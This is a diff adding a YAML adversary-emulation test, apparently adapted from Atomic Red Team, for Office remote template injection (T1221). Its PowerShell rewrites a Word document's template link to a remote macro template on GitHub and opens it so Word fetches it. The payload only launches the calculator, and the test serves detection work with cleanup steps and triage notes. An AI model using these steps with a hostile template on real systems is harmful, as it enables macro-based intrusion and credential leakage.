@@ -1,0 +1,103 @@
+attack_technique: T1221
+display_name: Template Injection
+tactics:
+  - stealth
+description: Adversaries put a reference to a remote template in an Office document, so the malicious content (macros,
+  exploits, credential-leaking UNC paths) is fetched only when the document is opened.
+defenses:
+  - Blocking macros in files from the internet.
+  - Egress filtering of SMB and inspection of template fetches by Office.
+tests:
+  - id: a66b6ca0-0347-43a1-9397-2b8f394aae58
+    name: Word document that loads a remote macro template
+    description: Opens ART's Calculator.docx in Word; its settings.xml.rels attaches a template from a URL, so Word
+      fetches opencalc.dotm, whose macro starts the calculator once macros are enabled.
+    source:
+      type: art
+      art_guid: 1489e08a-82c7-44ee-b769-51b72d03521d
+      art_name: WINWORD Remote Template Injection
+      changes: The document comes from the hash-pinned manifest and its template link is rewritten to an input pinned
+        to ART's commit (the original points at master); Word is driven through COM and the test checks the remote
+        template was attached, which is the injection itself (macros from internet templates are blocked by default,
+        so the calculator is reported but not required); runs only when Word is closed; cleanup stops the Word the
+        test started and deletes the copy.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      template_url:
+        description: Template the document attaches.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1221/src/opencalc.dotm
+    dependencies:
+      - tool: art-t1221-docx
+      - check: |-
+          if (Get-Process -Name winword -ErrorAction SilentlyContinue) { exit 1 }
+          if (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\Winword.exe" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Word is installed and closed
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1221"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory "$d\x" -Force | Out-Null
+        Copy-Item "#{tool:art-t1221-docx}" "$d\Calculator.zip"
+        Expand-Archive "$d\Calculator.zip" "$d\x"
+        $rels = "$d\x\word\_rels\settings.xml.rels"
+        (Get-Content $rels -Raw) -replace 'Target="[^"]+"', ('Target="' + "#{template_url}" + '"') | Set-Content $rels -Encoding UTF8 -NoNewline
+        Compress-Archive -Path "$d\x\*" -DestinationPath "$d\Calculator-out.zip" -Force
+        Move-Item "$d\Calculator-out.zip" "$d\Calculator.docx" -Force
+        Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1221-word.txt"
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1221-calc.txt"
+        $word = New-Object -ComObject Word.Application
+        $word.Visible = $false
+        $doc = $word.Documents.Open("$d\Calculator.docx")
+        Start-Sleep -Seconds 10
+        $t = $doc.AttachedTemplate.FullName
+        Write-Output "Attached template: $t"
+        $doc.Close([ref]0)
+        $word.Quit()
+        [void][Runtime.InteropServices.Marshal]::ReleaseComObject($word)
+        Write-Output "Calculators started: $(@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1221-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count)"
+        if ($t -notmatch "opencalc") { Write-Error "the remote template was not attached (blocked or unreachable)"; exit 1 }
+        exit 0
+      timeout_seconds: 300
+    success_criteria: Word attaches opencalc.dotm from the remote URL.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1221-word.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1221-word.txt") { @(Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        $before = @(Get-Content "$env:TEMP\simtest-T1221-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1221-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        Remove-Item "$env:TEMP\simtest-T1221" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1221") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1221-word.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1221-word.txt")
+          if (@(Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1221-word.txt" -Force
+        }
+        if (Test-Path "$env:TEMP\simtest-T1221-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1221-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1221-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Office documents whose relationships point at remote templates (attachedTemplate with http/https or
+        UNC targets), winword.exe making web or SMB requests on open, and .dotm downloads into the INetCache.
+      false_positives: Some organisations host templates on intranet servers; internet or UNC templates in documents
+        from outside are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1221/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1221/T1221.yaml
